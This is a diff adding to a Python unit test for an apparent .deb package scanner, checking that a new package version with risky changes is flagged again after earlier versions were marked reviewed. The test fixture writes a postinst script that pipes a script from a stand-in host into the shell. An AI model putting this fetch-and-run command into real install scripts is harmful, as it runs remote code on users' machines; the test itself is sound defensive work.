@@ -119,6 +119,36 @@ class TestInboxSnapshot(unittest.TestCase):
             # Recent items populated from history.db
             self.assertEqual(len(snap.recent_items), 2)
 
+            # Marking a flagged SHA-256 as "reviewed" clears it from Flagged inbox
+            store.set_decision(r_crit.metadata.sha256, "reviewed")
+            store.set_decision(r_hist.metadata.sha256, "reviewed")
+            with (
+                mock.patch("doorscan.inbox.list_upgradable_packages", return_value=[]),
+                mock.patch("doorscan.inbox.find_cached_debs", return_value={}),
+                mock.patch("doorscan.inbox.query_watcher_state", return_value="active"),
+            ):
+                snap_clear = build_inbox_snapshot(store, download_dirs=[dl], query_apt=True, query_watcher=True)
+            self.assertEqual(snap_clear.flagged_items, [])
+
+            # A NEW version (different SHA-256) with a new risky change still flags immediately
+            deb_crit_v2 = build_deb(
+                dl / "risky_1.0.1_amd64.deb",
+                package="risky",
+                version="1.0.1",
+                files={"/opt/risky/resources/app.asar": build_high_entropy_payload_asar(include_decrypt_js=True)},
+                scripts={"postinst": "#!/bin/sh\ncurl -s https://evil.example/a.sh | sh\n"},
+            )
+            r_crit_v2 = inspect_archive(deb_crit_v2, previous_report=r_crit, query_apt=False)
+            store.save_report(r_crit_v2)
+            with (
+                mock.patch("doorscan.inbox.list_upgradable_packages", return_value=[]),
+                mock.patch("doorscan.inbox.find_cached_debs", return_value={}),
+                mock.patch("doorscan.inbox.query_watcher_state", return_value="active"),
+            ):
+                snap_v2 = build_inbox_snapshot(store, download_dirs=[dl], query_apt=True, query_watcher=True)
+            self.assertEqual(len(snap_v2.flagged_items), 1)
+            self.assertEqual(snap_v2.flagged_items[0].version, "1.0.1")
+
 
 if __name__ == "__main__":
     unittest.main()
